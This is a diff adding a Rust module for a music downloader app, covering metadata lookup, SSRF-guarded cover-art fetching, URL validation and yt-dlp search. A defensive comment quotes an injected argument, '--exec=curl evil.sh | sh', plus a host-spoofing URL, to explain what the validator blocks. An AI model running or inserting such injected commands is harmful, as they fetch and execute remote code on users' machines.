@@ -1,0 +1,2417 @@
+use crate::WatcherState;
+use std::process::Command;
+
+/// 4-tier metadata extraction:
+/// 1. iTunes Search API (fastest, mainstream, includes cover art)
+/// 2. MusicBrainz API (indie, V-Pop, world music)
+/// 3. Ollama AI fallback (reasoning from title)
+/// 4. YouTube metadata heuristic (if all else fails)
+fn categorize_track(
+    yt_title: &str,
+    yt_uploader: &str,
+    yt_album: &str,
+    yt_thumbnail: &str,
+    agent_model: &str,
+    api_key: &str,
+    api_base_url: &str,
+) -> serde_json::Value {
+    categorize_track_with_lookup(
+        yt_title,
+        yt_uploader,
+        yt_album,
+        yt_thumbnail,
+        agent_model,
+        api_key,
+        api_base_url,
+        true,
+    )
+}
+
+/// `online_lookup = false` skips the iTunes / MusicBrainz / LLM tiers and uses
+/// YouTube's own metadata. This is what the "Auto-fix metadata" setting toggles;
+/// previously that switch was wired to nothing at all.
+#[allow(clippy::too_many_arguments)]
+fn categorize_track_with_lookup(
+    yt_title: &str,
+    yt_uploader: &str,
+    yt_album: &str,
+    yt_thumbnail: &str,
+    agent_model: &str,
+    api_key: &str,
+    api_base_url: &str,
+    online_lookup: bool,
+) -> serde_json::Value {
+    // First, clean the YouTube title for better search
+    let (clean_title, clean_artist) = parse_title_artist(yt_title, yt_uploader);
+    let search_query = format!("{} {}", clean_title, clean_artist);
+
+    if !online_lookup {
+        eprintln!("Auto-fix metadata disabled: using YouTube metadata as-is");
+        return serde_json::json!({
+            "title": clean_title,
+            "artist": clean_artist,
+            "album": if yt_album.is_empty() { format!("{} (Single)", clean_title) } else { yt_album.to_string() },
+            "genre": "",
+            "year": 0,
+            "cover_url": yt_thumbnail
+        });
+    }
+
+    // Tier 1: iTunes Search API (free, no API key, ~200ms)
+    eprintln!("Tier 1: Searching iTunes for: {}", search_query);
+    if let Some(mut meta) = search_itunes(&search_query) {
+        eprintln!("✅ iTunes match found!");
+        fill_missing_genre(&mut meta, agent_model, api_key, api_base_url);
+        return meta;
+    }
+
+    // Tier 2: MusicBrainz API (free, open, great for indie/V-Pop, ~300ms)
+    eprintln!("Tier 2: Searching MusicBrainz for: {}", search_query);
+    if let Some(mut meta) = search_musicbrainz(&clean_title, &clean_artist) {
+        eprintln!("✅ MusicBrainz match found!");
+        fill_missing_genre(&mut meta, agent_model, api_key, api_base_url);
+        return meta;
+    }
+
+    // Tier 3: Ollama AI (for songs not in any database, ~5-10s)
+    eprintln!("Tier 3: Asking AI to categorize: {}", yt_title);
+    if let Some(mut meta) = categorize_via_llm(
+        yt_title,
+        yt_uploader,
+        yt_album,
+        agent_model,
+        api_key,
+        api_base_url,
+    ) {
+        eprintln!("✅ AI metadata extracted");
+        if meta
+            .get("cover_url")
+            .and_then(|v| v.as_str())
+            .unwrap_or("")
+            .is_empty()
+        {
+            if let Some(obj) = meta.as_object_mut() {
+                obj.insert("cover_url".to_string(), serde_json::json!(yt_thumbnail));
+            }
+        }
+        return meta;
+    }
+
+    // Tier 4: YouTube metadata heuristic (instant)
+    eprintln!("Tier 4: Using YouTube metadata as fallback");
+    let mut final_meta = serde_json::json!({
+        "title": clean_title,
+        "artist": clean_artist,
+        "album": if yt_album.is_empty() { format!("{} (Single)", clean_title) } else { yt_album.to_string() },
+        "genre": "",
+        "year": 0,
+        "cover_url": yt_thumbnail
+    });
+
+    // Fill missing genre with AI
+    fill_missing_genre(&mut final_meta, agent_model, api_key, api_base_url);
+    final_meta
+}
+
+fn fill_missing_genre(
+    meta: &mut serde_json::Value,
+    agent_model: &str,
+    api_key: &str,
+    api_base_url: &str,
+) {
+    if let Some(obj) = meta.as_object_mut() {
+        let needs_genre = obj
+            .get("genre")
+            .and_then(|v| v.as_str())
+            .map(|s| s.trim().is_empty())
+            .unwrap_or(true);
+
+        if needs_genre {
+            let title = obj.get("title").and_then(|v| v.as_str()).unwrap_or("");
+            let artist = obj.get("artist").and_then(|v| v.as_str()).unwrap_or("");
+            if !title.is_empty() && !artist.is_empty() {
+                if let Some(genre) =
+                    get_genre_via_llm(title, artist, agent_model, api_key, api_base_url)
+                {
+                    obj.insert("genre".to_string(), serde_json::json!(genre));
+                }
+            }
+        }
+    }
+}
+
+/// Search iTunes for track metadata. Returns structured JSON or None.
+fn search_itunes(query: &str) -> Option<serde_json::Value> {
+    let encoded = query.replace(' ', "+");
+    let url = format!(
+        "https://itunes.apple.com/search?term={}&media=music&entity=song&limit=3",
+        encoded
+    );
+
+    let output = std::process::Command::new("curl")
+        .arg("-s")
+        .arg("--max-time")
+        .arg("10")
+        .arg(&url)
+        .output()
+        .ok()?;
+
+    if !output.status.success() {
+        return None;
+    }
+
+    let body = String::from_utf8_lossy(&output.stdout);
+    let resp: serde_json::Value = serde_json::from_str(&body).ok()?;
+
+    let results = resp.get("results")?.as_array()?;
+    let track = results.first()?;
+
+    let title = track.get("trackName")?.as_str()?.to_string();
+    let artist = track.get("artistName")?.as_str()?.to_string();
+    let album = track
+        .get("collectionName")
+        .and_then(|v| v.as_str())
+        .unwrap_or(&title)
+        .to_string();
+    let genre = track
+        .get("primaryGenreName")
+        .and_then(|v| v.as_str())
+        .unwrap_or("")
+        .to_string();
+    let year = track
+        .get("releaseDate")
+        .and_then(|v| v.as_str())
+        .and_then(|s| s.get(..4))
+        .and_then(|y| y.parse::<i64>().ok())
+        .unwrap_or(0);
+
+    // Get high-res cover art (replace 100x100 with 600x600)
+    let cover_url = track
+        .get("artworkUrl100")
+        .and_then(|v| v.as_str())
+        .map(|url| url.replace("100x100bb", "600x600bb"))
+        .unwrap_or_default();
+
+    Some(serde_json::json!({
+        "title": title,
+        "artist": artist,
+        "album": album,
+        "genre": genre,
+        "year": year,
+        "cover_url": cover_url
+    }))
+}
+
+/// Search MusicBrainz for track metadata. Great for indie, V-Pop, and world music.
+/// API docs: https://musicbrainz.org/doc/MusicBrainz_API
+fn search_musicbrainz(title: &str, artist: &str) -> Option<serde_json::Value> {
+    // URL-encode the query (MusicBrainz uses Lucene query syntax)
+    let query = format!(
+        "recording:\"{}\" AND artist:\"{}\"",
+        title.replace('"', ""),
+        artist.replace('"', "")
+    );
+    let encoded = query
+        .replace(' ', "%20")
+        .replace('"', "%22")
+        .replace('&', "%26");
+    let url = format!(
+        "https://musicbrainz.org/ws/2/recording/?query={}&fmt=json&limit=3",
+        encoded
+    );
+
+    let output = std::process::Command::new("curl")
+        .arg("-s")
+        .arg("--max-time")
+        .arg("10")
+        .arg("-H")
+        .arg("User-Agent: OmniMusic/0.1.0 (https://github.com/omni-music)")
+        .arg(&url)
+        .output()
+        .ok()?;
+
+    if !output.status.success() {
+        return None;
+    }
+
+    let body = String::from_utf8_lossy(&output.stdout);
+    let resp: serde_json::Value = serde_json::from_str(&body).ok()?;
+
+    let recordings = resp.get("recordings")?.as_array()?;
+    let rec = recordings.first()?;
+
+    // Check score threshold (MusicBrainz returns a relevance score 0-100)
+    let score = rec.get("score").and_then(|s| s.as_i64()).unwrap_or(0);
+    if score < 80 {
+        return None; // Low confidence match, skip
+    }
+
+    let mb_title = rec.get("title")?.as_str()?.to_string();
+
+    // Get artist name
+    let mb_artist = rec
+        .get("artist-credit")
+        .and_then(|ac| ac.as_array())
+        .and_then(|arr| arr.first())
+        .and_then(|a| a.get("name"))
+        .and_then(|n| n.as_str())
+        .unwrap_or(artist)
+        .to_string();
+
+    // Get first release (album) info
+    let releases = rec.get("releases").and_then(|r| r.as_array());
+    let (mb_album, mb_year) = if let Some(rels) = releases {
+        let first = rels.first();
+        let album = first
+            .and_then(|r| r.get("title"))
+            .and_then(|t| t.as_str())
+            .unwrap_or(&mb_title)
+            .to_string();
+        let year = first
+            .and_then(|r| r.get("date"))
+            .and_then(|d| d.as_str())
+            .and_then(|s| s.get(..4))
+            .and_then(|y| y.parse::<i64>().ok())
+            .unwrap_or(0);
+        (album, year)
+    } else {
+        (format!("{} (Single)", mb_title), 0)
+    };
+
+    // MusicBrainz doesn't provide cover art directly, but we can try
+    // Cover Art Archive via release MBID
+    let cover_url = releases
+        .and_then(|rels| rels.first())
+        .and_then(|r| r.get("id"))
+        .and_then(|id| id.as_str())
+        .map(|release_id| {
+            format!(
+                "https://coverartarchive.org/release/{}/front-500",
+                release_id
+            )
+        })
+        .unwrap_or_default();
+
+    Some(serde_json::json!({
+        "title": mb_title,
+        "artist": mb_artist,
+        "album": mb_album,
+        "genre": "",
+        "year": mb_year,
+        "cover_url": cover_url
+    }))
+}
+
+/// AI metadata extraction. Returns None if AI is unavailable.
+fn categorize_via_llm(
+    yt_title: &str,
+    yt_uploader: &str,
+    yt_album: &str,
+    agent_model: &str,
+    api_key: &str,
+    api_base_url: &str,
+) -> Option<serde_json::Value> {
+    let prompt = format!(
+        r#"You are a music metadata expert. Given a YouTube video title and uploader, extract the clean metadata.
+
+YouTube Title: "{}"
+Uploader: "{}"
+Album (if known): "{}"
+
+Output ONLY a JSON object with keys: title, artist, album, genre, year, cover_url. Do not output any markdown formatting or other text. Ensure title and artist are extremely clean."#,
+        yt_title, yt_uploader, yt_album
+    );
+
+    let client =
+        crate::llm_client::LlmClient::from_model_string(agent_model, api_key, api_base_url);
+
+    if let Ok(response_text) = client.send_prompt_blocking(&prompt) {
+        crate::llm_client::parse_json_from_response(&response_text).ok()
+    } else {
+        None
+    }
+}
+
+fn get_genre_via_llm(
+    title: &str,
+    artist: &str,
+    agent_model: &str,
+    api_key: &str,
+    api_base_url: &str,
+) -> Option<String> {
+    let prompt = format!(
+        r#"What is the single most accurate primary music genre for the song "{}" by "{}"?
+Respond with ONLY the genre name (e.g., Pop, R&B, Hip-Hop, Rock, K-Pop, V-Pop, EDM), no other text or explanation."#,
+        title, artist
+    );
+
+    let client =
+        crate::llm_client::LlmClient::from_model_string(agent_model, api_key, api_base_url);
+
+    if let Ok(mut genre) = client.send_prompt_blocking(&prompt) {
+        // If the LLM wraps it in a JSON object for some reason (since some might try to output JSON if they see "format": "json" in the payload)
+        if genre.trim().starts_with('{') {
+            if let Ok(parsed) = crate::llm_client::parse_json_from_response(&genre) {
+                if let Some(g) = parsed.get("genre").and_then(|v| v.as_str()) {
+                    genre = g.to_string();
+                }
+            }
+        }
+
+        let genre = genre.trim().trim_matches('"').to_string();
+        if genre.is_empty() || genre.len() > 30 || genre.contains('\n') {
+            None
+        } else {
+            Some(genre)
+        }
+    } else {
+        None
+    }
+}
+
+/// Maximum size we will pull down for a cover image (8 MiB).
+pub const MAX_IMAGE_BYTES: u64 = 8 * 1024 * 1024;
+
+/// Reject hosts that resolve to loopback / private / link-local / multicast
+/// addresses. Cover URLs come from the UI *and* from the LLM agent, so without
+/// this they double as an SSRF probe into the user's LAN and cloud metadata
+/// endpoints (169.254.169.254, 127.0.0.1:*, 10.0.0.0/8, ...).
+fn is_public_host(host: &str, port: u16) -> bool {
+    use std::net::{IpAddr, ToSocketAddrs};
+
+    let lower = host.trim_end_matches('.').to_ascii_lowercase();
+    if lower.is_empty()
+        || lower == "localhost"
+        || lower.ends_with(".localhost")
+        || lower.ends_with(".local")
+        || lower.ends_with(".internal")
+    {
+        return false;
+    }
+
+    let addrs = match (host, port).to_socket_addrs() {
+        Ok(a) => a,
+        Err(_) => return false,
+    };
+    let mut any = false;
+    for addr in addrs {
+        any = true;
+        let blocked = match addr.ip() {
+            IpAddr::V4(v4) => {
+                v4.is_loopback()
+                    || v4.is_private()
+                    || v4.is_link_local()
+                    || v4.is_broadcast()
+                    || v4.is_documentation()
+                    || v4.is_unspecified()
+                    || v4.is_multicast()
+                    // 100.64.0.0/10 (CGNAT) and 192.0.0.0/24
+                    || (v4.octets()[0] == 100 && (64..128).contains(&v4.octets()[1]))
+                    || (v4.octets()[0] == 192 && v4.octets()[1] == 0 && v4.octets()[2] == 0)
+            }
+            IpAddr::V6(v6) => {
+                v6.is_loopback()
+                    || v6.is_unspecified()
+                    || v6.is_multicast()
+                    // fc00::/7 unique-local and fe80::/10 link-local
+                    || (v6.segments()[0] & 0xfe00) == 0xfc00
+                    || (v6.segments()[0] & 0xffc0) == 0xfe80
+                    || v6.to_ipv4_mapped().map(|m| m.is_loopback() || m.is_private()).unwrap_or(false)
+            }
+        };
+        if blocked {
+            return false;
+        }
+    }
+    any
+}
+
+/// Validate an http(s) URL that we are about to fetch server-side.
+fn validate_fetch_url(url: &str) -> Result<(), String> {
+    let lower = url.trim().to_ascii_lowercase();
+    let (rest, default_port) = match lower.strip_prefix("https://") {
+        Some(r) => (r, 443u16),
+        None => match lower.strip_prefix("http://") {
+            Some(r) => (r, 80u16),
+            None => return Err("Only http(s) URLs are allowed".to_string()),
+        },
+    };
+    let authority = rest.split(['/', '?', '#']).next().unwrap_or("");
+    let host_port = authority.rsplit('@').next().unwrap_or(authority);
+    let (host, port) = match host_port.rsplit_once(':') {
+        // Don't split bare IPv6 literals like "[::1]".
+        Some((h, p))
+            if !h.ends_with(']') && p.chars().all(|c| c.is_ascii_digit()) && !p.is_empty() =>
+        {
+            (h, p.parse::<u16>().unwrap_or(default_port))
+        }
+        _ => (host_port, default_port),
+    };
+    let host = host.trim_start_matches('[').trim_end_matches(']');
+    if !is_public_host(host, port) {
+        return Err(format!("Refusing to fetch from non-public host '{}'", host));
+    }
+    Ok(())
+}
+
+/// Fetch a remote image with SSRF guards, a timeout and a hard size cap.
+/// Returns the raw bytes, or an error string describing why it was refused.
+pub fn fetch_remote_image(url: &str) -> Result<Vec<u8>, String> {
+    use std::io::Read;
+
+    validate_fetch_url(url)?;
+
+    let client = reqwest::blocking::Client::builder()
+        .timeout(std::time::Duration::from_secs(20))
+        // Validate every redirect hop so an allowed host cannot bounce us to
+        // http://169.254.169.254/.
+        .redirect(reqwest::redirect::Policy::custom(|attempt| {
+            if attempt.previous().len() >= 5 {
+                return attempt.error("too many redirects");
+            }
+            match validate_fetch_url(attempt.url().as_str()) {
+                Ok(()) => attempt.follow(),
+                Err(e) => attempt.error(std::io::Error::other(e)),
+            }
+        }))
+        .build()
+        .map_err(|e| e.to_string())?;
+
+    let mut response = client.get(url).send().map_err(|e| e.to_string())?;
+    if !response.status().is_success() {
+        return Err(format!("HTTP {}", response.status()));
+    }
+    if let Some(len) = response.content_length() {
+        if len > MAX_IMAGE_BYTES {
+            return Err(format!("Image too large ({} bytes)", len));
+        }
+    }
+    let is_image = response
+        .headers()
+        .get(reqwest::header::CONTENT_TYPE)
+        .and_then(|v| v.to_str().ok())
+        .map(|ct| ct.trim_start().to_ascii_lowercase().starts_with("image/"))
+        // Some CDNs omit the header entirely; the magic-byte check below still applies.
+        .unwrap_or(true);
+    if !is_image {
+        return Err("URL did not return an image".to_string());
+    }
+
+    let mut bytes = Vec::new();
+    response
+        .by_ref()
+        .take(MAX_IMAGE_BYTES + 1)
+        .read_to_end(&mut bytes)
+        .map_err(|e| e.to_string())?;
+    if bytes.len() as u64 > MAX_IMAGE_BYTES {
+        return Err("Image exceeds the 8 MiB limit".to_string());
+    }
+    if !looks_like_image(&bytes) {
+        return Err("Downloaded data is not a recognised image".to_string());
+    }
+    Ok(bytes)
+}
+
+/// Magic-byte sniff for the formats we embed / display.
+pub fn looks_like_image(data: &[u8]) -> bool {
+    data.starts_with(b"\x89PNG\r\n\x1a\n")
+        || data.starts_with(b"\xFF\xD8\xFF")
+        || data.starts_with(b"GIF8")
+        || data.starts_with(b"BM")
+        || (data.len() > 12 && data.starts_with(b"RIFF") && &data[8..12] == b"WEBP")
+}
+
+/// Hosts `download_youtube` will hand to yt-dlp.
+const ALLOWED_DOWNLOAD_HOSTS: &[&str] = &[
+    "youtube.com",
+    "www.youtube.com",
+    "m.youtube.com",
+    "music.youtube.com",
+    "youtu.be",
+    "soundcloud.com",
+    "www.soundcloud.com",
+    "m.soundcloud.com",
+    "on.soundcloud.com",
+];
+
+/// Validate a user/agent supplied media URL before it reaches `yt-dlp`.
+///
+/// Two problems this closes:
+///  1. A value starting with `-` (e.g. `--exec=curl evil.sh | sh`) is parsed by
+///     yt-dlp as an *option*, not a URL — i.e. arbitrary command execution.
+///  2. Any non-http(s) scheme (`file://`, `ftp://`, …) or arbitrary host lets
+///     the downloader reach into the local filesystem / intranet.
+pub fn validate_media_url(url: &str) -> Result<String, String> {
+    let trimmed = url.trim();
+    if trimmed.is_empty() {
+        return Err("URL không được để trống.".to_string());
+    }
+    if trimmed.starts_with('-') {
+        return Err("URL không hợp lệ (không được bắt đầu bằng '-').".to_string());
+    }
+    let lower = trimmed.to_ascii_lowercase();
+    let rest = match lower
+        .strip_prefix("https://")
+        .or_else(|| lower.strip_prefix("http://"))
+    {
+        Some(r) => r,
+        None => return Err("Chỉ hỗ trợ URL http:// hoặc https://.".to_string()),
+    };
+    // Authority ends at the first '/', '?' or '#'. Strip userinfo and port so
+    // `https://youtube.com@evil.com/` cannot masquerade as an allowed host.
+    let authority = rest.split(['/', '?', '#']).next().unwrap_or("");
+    let host_port = authority.rsplit('@').next().unwrap_or(authority);
+    let host = host_port.split(':').next().unwrap_or(host_port);
+    if host.is_empty() {
+        return Err("URL không có tên miền hợp lệ.".to_string());
+    }
+    if !ALLOWED_DOWNLOAD_HOSTS.contains(&host) {
+        return Err(format!(
+            "Tên miền '{}' không được hỗ trợ. Chỉ chấp nhận YouTube và SoundCloud.",
+            host
+        ));
+    }
+    Ok(trimmed.to_string())
+}
+
+/// Turn arbitrary (LLM- or YouTube-supplied) metadata into a single safe path
+/// component. Strips separators, `..`, control characters and leading dots so
+/// an artist named `../../..` cannot write outside the library directory.
+pub fn sanitize_path_component(raw: &str, fallback: &str) -> String {
+    let cleaned: String = raw
+        .chars()
+        .map(|c| {
+            if c.is_control() || "/\\:*?\"<>|".contains(c) {
+                '_'
+            } else {
+                c
+            }
+        })
+        .collect();
+    let cleaned = cleaned.trim().trim_matches('.').trim();
+    // Reserved Windows device names would also resolve to something unexpected.
+    let upper = cleaned.to_ascii_uppercase();
+    let reserved = matches!(upper.as_str(), "CON" | "PRN" | "AUX" | "NUL")
+        || (upper.len() == 4
+            && (upper.starts_with("COM") || upper.starts_with("LPT"))
+            && upper.as_bytes()[3].is_ascii_digit());
+    if cleaned.is_empty() || reserved {
+        return fallback.to_string();
+    }
+    // Keep well under the common 255-byte filename limit.
+    let mut out = String::new();
+    for ch in cleaned.chars() {
+        if out.len() + ch.len_utf8() > 120 {
+            break;
+        }
+        out.push(ch);
+    }
+    let out = out.trim().trim_matches('.').trim().to_string();
+    if out.is_empty() {
+        fallback.to_string()
+    } else {
+        out
+    }
+}
+
+/// Simple heuristic to split "Artist - Title" from YouTube titles.
+fn parse_title_artist(yt_title: &str, yt_uploader: &str) -> (String, String) {
+    for sep in [" - ", " – ", " — ", " | "] {
+        if let Some(pos) = yt_title.find(sep) {
+            let artist = yt_title[..pos].trim().to_string();
+            let title = yt_title[pos + sep.len()..].trim().to_string();
+            let title = title
+                .replace("(Official Video)", "")
+                .replace("(Official Music Video)", "")
+                .replace("(Lyric Video)", "")
+                .replace("(Official MV)", "")
+                .replace("[Official Video]", "")
+                .replace("[MV]", "")
+                .replace("| Official MV", "")
+                .trim()
+                .to_string();
+            return (title, artist);
+        }
+    }
+    (yt_title.to_string(), yt_uploader.to_string())
+}
+
+/// Apply ID3 tags from metadata JSON, download cover art, and move the MP3
+/// to an organized path: library_dir/Artist/Album/Title.mp3
+/// Returns the final path if successful.
+fn apply_tags_and_move(
+    mp3_path: &std::path::Path,
+    meta: &serde_json::Value,
+    library_dir: &std::path::Path,
+) -> Option<std::path::PathBuf> {
+    use lofty::prelude::*;
+
+    let title = meta
+        .get("title")
+        .and_then(|v| v.as_str())
+        .unwrap_or("Unknown Title");
+    let artist = meta
+        .get("artist")
+        .and_then(|v| v.as_str())
+        .unwrap_or("Unknown Artist");
+    let album = meta
+        .get("album")
+        .and_then(|v| v.as_str())
+        .unwrap_or("Unknown Album");
+    let genre = meta.get("genre").and_then(|v| v.as_str()).unwrap_or("");
+    let cover_url = meta.get("cover_url").and_then(|v| v.as_str()).unwrap_or("");
+
+    // Open and tag the file
+    let mut tagged_file = match lofty::probe::Probe::open(mp3_path).and_then(|p| p.read()) {
+        Ok(f) => f,
+        Err(e) => {
+            eprintln!("Failed to open MP3 for tagging: {}", e);
+            return None;
+        }
+    };
+
+    let tag = match tagged_file.primary_tag_mut() {
+        Some(t) => t,
+        None => {
+            let tag_type = tagged_file.primary_tag_type();
+            tagged_file.insert_tag(lofty::tag::Tag::new(tag_type));
+            tagged_file.primary_tag_mut().unwrap()
+        }
+    };
+
+    tag.set_title(title.to_string());
+    tag.set_artist(artist.to_string());
+    tag.set_album(album.to_string());
+    if !genre.is_empty() {
+        tag.set_genre(genre.to_string());
+    }
+
+    // Download and embed cover art (SSRF-guarded, size-capped).
+    if !cover_url.is_empty() {
+        eprintln!("Downloading cover art: {}", cover_url);
+        match fetch_remote_image(cover_url) {
+            Ok(bytes) if !bytes.is_empty() => {
+                let mime = if bytes.starts_with(b"\x89PNG\r\n\x1a\n") {
+                    lofty::picture::MimeType::Png
+                } else {
+                    lofty::picture::MimeType::Jpeg
+                };
+                tag.push_picture(lofty::picture::Picture::new_unchecked(
+                    lofty::picture::PictureType::CoverFront,
+                    Some(mime),
+                    None,
+                    bytes,
+                ));
+            }
+            Ok(_) => {}
+            Err(e) => eprintln!("Skipping cover art {}: {}", cover_url, e),
+        }
+    }
+
+    if let Err(e) = tag.save_to_path(mp3_path, lofty::config::WriteOptions::default()) {
+        eprintln!("Failed to save ID3 tags: {}", e);
+        return None;
+    }
+
+    // Create organized directory: Library/Artist/Album/
+    // Metadata here comes from an LLM / iTunes / YouTube, so it is untrusted:
+    // sanitize each component instead of only replacing separator characters.
+    let target_dir = library_dir
+        .join(sanitize_path_component(artist, "Unknown Artist"))
+        .join(sanitize_path_component(album, "Unknown Album"));
+    if let Err(e) = std::fs::create_dir_all(&target_dir) {
+        eprintln!("Failed to create dir: {}", e);
+        return None;
+    }
+
+    let safe_title = sanitize_path_component(title, "Unknown Title");
+    // Don't silently overwrite a different track that happens to share a title.
+    let mut target_path = target_dir.join(format!("{}.mp3", safe_title));
+    let mut dedupe = 1;
+    while target_path.exists() && target_path != mp3_path {
+        target_path = target_dir.join(format!("{} ({}).mp3", safe_title, dedupe));
+        dedupe += 1;
+        if dedupe > 999 {
+            eprintln!("Too many name collisions for '{}'", safe_title);
+            return None;
+        }
+    }
+    if let Err(e) = std::fs::rename(mp3_path, &target_path) {
+        // rename fails across mount points, try copy+delete
+        if let Err(e2) = std::fs::copy(mp3_path, &target_path) {
+            eprintln!("Failed to move file: {} / {}", e, e2);
+            return None;
+        }
+        let _ = std::fs::remove_file(mp3_path);
+    }
+
+    eprintln!("✅ Moved to: {}", target_path.display());
+    Some(target_path)
+}
+
+// ─────────────────── YouTube Search via yt-dlp ────────────────────
+
+#[derive(serde::Serialize, serde::Deserialize, Debug, Clone)]
+pub struct YouTubeSearchResult {
+    pub id: String,
+    pub title: String,
+    pub url: String,
+    pub channel: String,
+    pub duration_string: String,
+    pub thumbnail_url: String,
+    pub view_count: u64,
+}
+
+/// Search YouTube using yt-dlp's built-in `ytsearch` feature.
+/// Free, no API key required. Returns up to `limit` results.
+#[tauri::command]
+pub fn search_youtube(
+    query: String,
+    limit: Option<u32>,
+) -> Result<Vec<YouTubeSearchResult>, String> {
+    let ytdlp_bin = find_command("yt-dlp")
+        .ok_or_else(|| "yt-dlp is not installed. Please run: uv tool install yt-dlp (or pipx install yt-dlp)".to_string())?;
+
+    let n = limit.unwrap_or(8).min(20);
+    let search_query = format!("ytsearch{}:{}", n, query);
+
+    let output = Command::new(&ytdlp_bin)
+        .arg(&search_query)
+        .arg("--flat-playlist")
+        .arg("--dump-json")
+        .arg("--no-warnings")
+        .output()
+        .map_err(|e| format!("Failed to run yt-dlp search: {}", e))?;
+
+    if !output.status.success() {
+        let stderr = String::from_utf8_lossy(&output.stderr);
+        return Err(format!("yt-dlp search failed: {}", stderr.trim()));
+    }
+
+    let results = parse_flat_playlist(&String::from_utf8_lossy(&output.stdout));
+
+    // Warm the top hit's stream URL while the user reads the results. Resolving
+    // one costs ~2.8 s, almost all of it a round trip to YouTube that cannot be
+    // compressed — but it can happen before the click instead of after it.
+    if let Some(first) = results.first() {
+        crate::streamer::prefetch_stream_url(&first.id);
+    }
+
+    Ok(results)
+}
+
+/// Parse `yt-dlp --flat-playlist --dump-json` output — one JSON object per line.
+///
+/// Shared by plain search and mix fetching: both ask yt-dlp for the same shape,
+/// and keeping two copies of ~60 lines of field extraction is exactly how the
+/// two would drift apart.
+fn parse_flat_playlist(stdout: &str) -> Vec<YouTubeSearchResult> {
+    let mut results = Vec::new();
+
+    for line in stdout.lines() {
+        let line = line.trim();
+        if line.is_empty() {
+            continue;
+        }
+
+        let json: serde_json::Value = match serde_json::from_str(line) {
+            Ok(v) => v,
+            Err(_) => continue,
+        };
+
+        let id = json
+            .get("id")
+            .and_then(|v| v.as_str())
+            .unwrap_or("")
+            .to_string();
+        let title = json
+            .get("title")
+            .and_then(|v| v.as_str())
+            .unwrap_or("Unknown")
+            .to_string();
+        let url = json
+            .get("url")
+            .or_else(|| json.get("webpage_url"))
+            .and_then(|v| v.as_str())
+            .unwrap_or("")
+            .to_string();
+        let channel = json
+            .get("channel")
+            .or_else(|| json.get("uploader"))
+            .and_then(|v| v.as_str())
+            .unwrap_or("")
+            .to_string();
+        let duration_string = json
+            .get("duration_string")
+            .and_then(|v| v.as_str())
+            .unwrap_or({
+                // Fallback: compute from duration seconds
+                ""
+            })
+            .to_string();
+
+        // If duration_string is empty, compute from duration float
+        let duration_string = if duration_string.is_empty() {
+            if let Some(dur) = json.get("duration").and_then(|v| v.as_f64()) {
+                let secs = dur as u64;
+                let m = secs / 60;
+                let s = secs % 60;
+                format!("{}:{:02}", m, s)
+            } else {
+                "0:00".to_string()
+            }
+        } else {
+            duration_string
+        };
+
+        // Pick best thumbnail
+        let thumbnail_url = json
+            .get("thumbnails")
+            .and_then(|t| t.as_array())
+            .and_then(|arr| {
+                // Prefer 720p thumbnail (second entry usually)
+                arr.iter().rev().find_map(|thumb| {
+                    thumb
+                        .get("url")
+                        .and_then(|u| u.as_str())
+                        .map(|s| s.to_string())
+                })
+            })
+            .or_else(|| {
+                // Fallback: construct from video ID
+                if !id.is_empty() {
+                    Some(format!("https://i.ytimg.com/vi/{}/hqdefault.jpg", id))
+                } else {
+                    None
+                }
+            })
+            .unwrap_or_default();
+
+        let view_count = json.get("view_count").and_then(|v| v.as_u64()).unwrap_or(0);
+
+        if !id.is_empty() {
+            results.push(YouTubeSearchResult {
+                id,
+                title,
+                url,
+                channel,
+                duration_string,
+                thumbnail_url,
+                view_count,
+            });
+        }
+    }
+
+    results
+}
+
+/// How many mix entries to fetch when the caller does not say.
+///
+/// A YouTube mix is ~840 entries and asking for all of them costs ~25 s; the
+/// first dozen cost ~3 s and are the only ones a listener reaches before the
+/// queue is refilled anyway.
+pub const DEFAULT_MIX_LIMIT: u32 = 12;
+
+/// Fetch YouTube's own "Mix" (radio) for a video — the same suggestion list the
+/// YouTube UI autoplays from.
+///
+/// A mix is a real playlist whose id is `RD` + the video id, so yt-dlp can
+/// expand it with no API key. That is what makes these suggestions YouTube's
+/// rather than ours: genre matching on a local library cannot approximate it.
+///
+/// The seed video is dropped — YouTube returns it as entry one, and keeping it
+/// would replay the song that just ended.
+pub fn fetch_youtube_mix(
+    video_id: &str,
+    limit: Option<u32>,
+) -> Result<Vec<YouTubeSearchResult>, String> {
+    // The id is interpolated into a URL and a CLI argument; reject anything
+    // that is not a plain YouTube id before it reaches either.
+    if !crate::streamer::is_valid_video_id(video_id) {
+        return Err(format!("Video ID không hợp lệ: '{}'", video_id));
+    }
+
+    let ytdlp_bin = find_command("yt-dlp")
+        .ok_or_else(|| "yt-dlp is not installed. Please run: uv tool install yt-dlp (or pipx install yt-dlp)".to_string())?;
+
+    // +1 because the seed itself occupies the first slot and is discarded.
+    let n = limit.unwrap_or(DEFAULT_MIX_LIMIT).clamp(1, 50) + 1;
+    let url = format!(
+        "https://www.youtube.com/watch?v={}&list=RD{}",
+        video_id, video_id
+    );
+
+    let output = Command::new(&ytdlp_bin)
+        .arg(&url)
+        .arg("--flat-playlist")
+        // Without this yt-dlp walks the whole ~840-entry mix.
+        .arg("--playlist-end")
+        .arg(n.to_string())
+        .arg("--dump-json")
+        .arg("--no-warnings")
+        .output()
+        .map_err(|e| format!("Failed to run yt-dlp mix: {}", e))?;
+
+    if !output.status.success() {
+        let stderr = String::from_utf8_lossy(&output.stderr);
+        return Err(format!("yt-dlp mix failed: {}", stderr.trim()));
+    }
+
+    let mut results = parse_flat_playlist(&String::from_utf8_lossy(&output.stdout));
+    results.retain(|r| r.id != video_id);
+    Ok(results)
+}
+
+/// Directories to search for a helper binary, per platform.
+///
+/// User-managed tools (uv, pipx, cargo) are checked before system directories so
+/// a working user copy wins over a broken system installation. This matters for
+/// macOS GUI apps, which do not inherit a shell `$PATH`.
+///
+/// Pure and platform-parameterised so the Windows layout is exercised by tests
+/// on any host — otherwise it could only ever be validated by shipping to a
+/// Windows machine.
+pub fn command_search_prefixes(
+    windows: bool,
+    home: &str,
+    local_appdata: &str,
+    program_files: &str,
+) -> Vec<String> {
+    if windows {
+        vec![
+            format!("{}\\Microsoft\\WinGet\\Links\\", local_appdata),
+            format!("{}\\Programs\\", local_appdata),
+            format!("{}\\", program_files),
+            format!("{}\\.cargo\\bin\\", home),
+            format!("{}\\bin\\", home),
+        ]
+    } else {
+        // User-managed tools (uv, pipx, cargo) are placed ahead of system
+        // directories so a working user copy wins over a broken system one.
+        vec![
+            format!("{}/.local/bin/", home),
+            "/opt/homebrew/bin/".to_string(),
+            "/usr/local/bin/".to_string(),
+            "/usr/bin/".to_string(),
+            "/bin/".to_string(),
